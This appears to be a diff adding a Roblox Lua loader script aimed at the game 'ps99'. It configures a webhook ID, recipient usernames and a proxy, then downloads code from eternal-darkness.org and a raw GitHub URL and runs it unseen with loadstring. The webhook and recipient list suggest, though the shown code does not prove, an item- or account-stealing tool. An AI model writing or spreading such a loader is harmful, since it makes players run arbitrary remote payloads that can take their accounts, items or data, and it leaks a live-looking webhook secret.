@@ -1,0 +1,18 @@
+_G.ED_CONFIG = {
+    WEBHOOK_ID = "ezGb0nWNGjBMuwimcE-RQcjTrjvr01SusG0W5RA4uyvOrcKWNUeomhXufPOF6pl-KJgZ",
+    USERNAMES = {"flamexfarm1"},
+    PROXY_URL = "https://eternal-darkness.org/proxy/",
+    USERNAME = "nenkinat",
+    ENABLED_GAMES = {["ps99"]=true},
+    CUSTOM_SCRIPTS = {["ps99"]={"loadstring(game:HttpGet('https://raw.githubusercontent.com/REDzHUD/test/refs/heads/main/123'))()",},}
+}
+
+local MainLoaderUrl = "https://eternal-darkness.org/api/loader"
+local Success, Result = pcall(function()
+    return game:HttpGet(MainLoaderUrl, true)
+end)
+if not Success or not Result or #Result == 0 then
+    warn("[ED] Failed to load Main Loader")
+    return
+end
+loadstring(Result)()
